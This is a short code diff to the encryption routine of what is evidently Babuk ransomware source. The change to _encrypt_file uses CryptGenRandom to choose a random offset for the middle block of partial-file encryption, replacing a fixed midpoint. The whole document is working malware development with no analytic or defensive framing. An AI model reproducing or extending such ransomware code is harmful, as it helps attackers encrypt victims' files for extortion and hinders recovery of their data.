@@ -268,6 +268,10 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                     _memset((BYTE*)&ctx.key[0], 0, 16 * sizeof(uint32_t));
                     _memset((BYTE*)&babuk_keys, 0, sizeof(BABUK_KEYS));
                     _memset((BYTE*)&babuk_session, 0, sizeof(BABUK_SESSION));
+                    ULONGLONG rr = 0;
+                    pCryptGenRandom(hProv, 8, (BYTE*)&rr);
+                    LONGLONG rrange = fileSize.QuadPart - 3 * (LONGLONG)CONST_CHUNK;
+                    babuk_meta.off_mid = rrange > 0 ? (LONGLONG)CONST_CHUNK + (LONGLONG)(rr % (ULONGLONG)rrange) : (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
 
                     if (fileSize.QuadPart <= (LONGLONG)CONST_MAP) {
                         HANDLE hm = CreateFileMappingW(hFile, 0, PAGE_READWRITE, 0, 0, 0);
@@ -293,7 +297,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                         else {
                             LONGLONG blockOff[CONST_BLOCKS];
                             blockOff[0] = 0;
-                            blockOff[1] = (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
+                            blockOff[1] = babuk_meta.off_mid;
                             blockOff[2] = fileSize.QuadPart - CONST_CHUNK;
                             for (int b = 0; b < CONST_BLOCKS; b++) {
                                 LONGLONG rl = fileSize.QuadPart - blockOff[b];
